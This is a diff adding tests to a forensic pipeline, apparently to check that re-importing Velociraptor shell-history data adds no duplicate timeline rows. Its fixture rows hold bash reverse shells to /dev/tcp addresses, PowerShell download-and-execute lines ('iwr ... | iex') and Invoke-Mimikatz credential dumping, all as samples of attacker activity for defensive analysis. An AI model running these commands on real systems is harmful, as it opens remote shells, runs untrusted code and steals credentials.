@@ -2145,3 +2145,55 @@ describe("pipeline shell-history import — PowerShell console history", () => {
     expect(grades(after)["Invoke-Mimikatz -DumpCreds"]).toBe("High");
   });
 });
+
+// #4229: a row's text is what a second import is matched on, so each row must read differently.
+describe("pipeline Velociraptor import — typed command lines imported twice", () => {
+  const linux = (Line: string, OSPath: string) => ({ Line, OSPath, _Source: "Linux.Sys.BashHistory" });
+  const windows = (Line: string, user = "user1") => ({
+    Line,
+    OSPath: `C:\\Users\\${user}\\ConsoleHost_history.txt`,
+    _Source: "Windows.System.Powershell.PSReadline",
+  });
+  const SHELL = "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1";
+  const ROWS = [
+    linux(SHELL, "/home/user1.example/.bash_history"),
+    linux(SHELL, "/root/.bash_history"),
+    linux("bash -i >& /dev/tcp/198.51.100.77/4445 0>&1", "/root/.bash_history"),
+    windows("iwr http://203.0.113.5/a.ps1 | iex"),
+    windows("iwr http://198.51.100.77/a.ps1 | iex"),
+  ];
+
+  const importAs = async (rows: object[], idPrefix: string) => {
+    const state = await new AnalysisPipeline({
+      stateStore,
+      imageLoader: async () => ({ base64: "", mimeType: "image/webp" }),
+    }).importVelociraptor("c1", JSON.stringify(rows), {
+      label: `${idPrefix}_history.json`,
+      idPrefix,
+      importedAt: "2026-05-28T10:00:00.000Z",
+    });
+    return state.forensicTimeline.map((e) => e.description).sort();
+  };
+
+  it("adds no row the second time", async () => {
+    const before = await importAs(ROWS, "v1");
+    expect(new Set(before).size).toBe(ROWS.length);
+    expect(await importAs(ROWS, "v2")).toEqual(before);
+  });
+
+  it.each([
+    [
+      "one account's shell sessions",
+      [
+        linux(SHELL, "/Users/user1/.zsh_sessions/0A1B2C3D.history"),
+        linux(SHELL, "/Users/user1/.zsh_sessions/4E5F6A7B.history"),
+        linux(SHELL, "/Users/user1/.zsh_history"),
+      ],
+    ],
+    ["two PowerShell users", [windows("Invoke-Mimikatz"), windows("Invoke-Mimikatz", "user2")]],
+  ])("keeps the same line from the files of %s on one row", async (_name, rows) => {
+    const before = await importAs(rows, "v1");
+    expect(before).toHaveLength(1);
+    expect(await importAs(rows, "v2")).toEqual(before);
+  });
+});
